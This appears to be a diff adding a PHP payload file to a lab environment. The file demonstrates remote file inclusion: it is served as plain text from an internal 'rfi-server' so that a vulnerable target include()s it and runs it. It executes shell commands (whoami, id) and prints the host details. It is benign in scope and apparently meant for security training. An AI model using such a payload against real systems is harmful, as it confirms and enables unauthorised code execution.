@@ -1,0 +1,19 @@
+<?php
+/**
+ * Benign RFI Proof-of-Execution File
+ *
+ * Served as .txt from the internal rfi-server container so the HTTP server
+ * delivers raw PHP source code to the vulnerable target, which then parses
+ * and executes it via include().
+ *
+ * Contains only benign, read-only system identification calls.
+ */
+echo "<div style='border:2px solid #ef4444; background:#2a1215; color:#fecaca; padding:1rem; border-radius:8px; font-family:monospace;'>";
+echo "<strong>[RFI PROOF OF EXECUTION]</strong><br>";
+echo "Remote file successfully fetched from <code>rfi-server</code> and executed on target.<br><br>";
+echo "<strong>Executed as (whoami):</strong> " . htmlspecialchars(trim((string) shell_exec('whoami'))) . "<br>";
+echo "<strong>User/Group (id):</strong> " . htmlspecialchars(trim((string) shell_exec('id'))) . "<br>";
+echo "<strong>Container Hostname:</strong> " . htmlspecialchars(gethostname() ?: 'unknown') . "<br>";
+echo "<strong>PHP Version:</strong> " . htmlspecialchars(PHP_VERSION);
+echo "</div>";
+?>
